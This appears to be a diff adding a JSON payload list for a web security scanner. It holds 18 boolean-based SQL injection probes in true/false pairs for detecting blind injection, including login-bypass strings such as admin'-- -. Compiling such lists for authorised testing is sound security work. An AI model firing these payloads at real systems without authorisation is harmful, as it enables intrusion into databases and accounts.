@@ -1,0 +1,25 @@
+{
+  "name": "SQL injection boolean probes",
+  "category": "sqli",
+  "purpose": "Compare a true and a false condition to find blind SQL injection.",
+  "values": [
+    "' OR '1'='1",
+    "' OR '1'='2",
+    "' AND '1'='1",
+    "' AND '1'='2",
+    "1 OR 1=1",
+    "1 OR 1=2",
+    "1 AND 1=1",
+    "1 AND 1=2",
+    "' OR 1=1-- -",
+    "' OR 1=2-- -",
+    "') OR ('1'='1",
+    "') OR ('1'='2",
+    "\" OR \"1\"=\"1",
+    "\" OR \"1\"=\"2",
+    "' OR 'a'='a",
+    "' OR 'a'='b",
+    "admin'-- -",
+    "admin' OR '1'='1"
+  ]
+}
